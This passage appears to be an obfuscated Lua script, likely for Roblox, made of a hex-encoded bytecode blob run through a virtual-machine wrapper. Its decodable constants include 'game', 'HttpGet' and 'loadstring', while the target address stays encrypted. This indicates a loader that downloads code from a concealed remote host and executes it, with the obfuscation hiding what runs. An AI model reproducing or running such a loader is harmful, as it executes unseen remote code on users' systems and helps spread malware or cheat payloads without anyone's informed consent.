022Q0054000C00034Q0054000D00044Q000E000E00014Q004C000F00014Q003F000F0006000F001038000F0001000F2Q004C001000014Q003F0010000600100010380010000100100020340010001000012Q004F000D00104Q0036000C6Q0001000A3Q000200201D000A000A00022Q00240009000A4Q001100073Q000100042Q0003000500012Q0054000300054Q000E000400024Q002A000300044Q004D00036Q00073Q00017Q000E3Q0003053Q007063612Q6C03043Q007479706503063Q009FE95E3B1C4B03073Q001AEC9D2C52722C028Q0003043Q007761726E03063Q00737472696E6703063Q00666F726D6174031F3Q00112DDC5E2720CC153D3AD3666A08D452262BD11B3E21955D2F3AD6536A6BC603043Q003B4A4EB5030A3Q006C6F6164737472696E6703243Q001ED2535FBE2BC8144DA723EC1A79BC28C15356B665D42Q48BC37915354F360C2001AF63603053Q00D345B12Q3A03083Q00746F737472696E6701374Q005400016Q000E00026Q0027000100010002001228000200013Q00064200033Q000100012Q000D3Q00014Q000800020002000300063E0002001500013Q0004553Q00150001001228000400024Q000E000500034Q003B0004000200022Q0054000500013Q00125C000600033Q00125C000700044Q004400050007000200062E00040015000100050004553Q001500012Q004C000400033Q00264500040021000100050004553Q00210001001228000400063Q001228000500073Q0020120005000500082Q0054000600013Q00125C000700093Q00125C0008000A4Q00440006000800022Q000E000700014Q004F000500074Q001100043Q00012Q005B000400044Q001E000400023Q0012280004000B4Q000E000500034Q000800040002000500065900040035000100010004553Q00350001001228000600063Q001228000700073Q0020120007000700082Q0054000800013Q00125C0009000C3Q00125C000A000D4Q00440008000A00022Q000E00095Q001228000A000E4Q000E000B00054Q0024000A000B4Q003600076Q001100063Q00012Q005B000600064Q001E000600024Q001E000400024Q00073Q00013Q00013Q00023Q0003043Q0067616D6503073Q00482Q747047657400063Q0012283Q00013Q00200B5Q00022Q005400026Q002A3Q00024Q004D8Q00073Q00017Q00", GetFEnv(), ...);
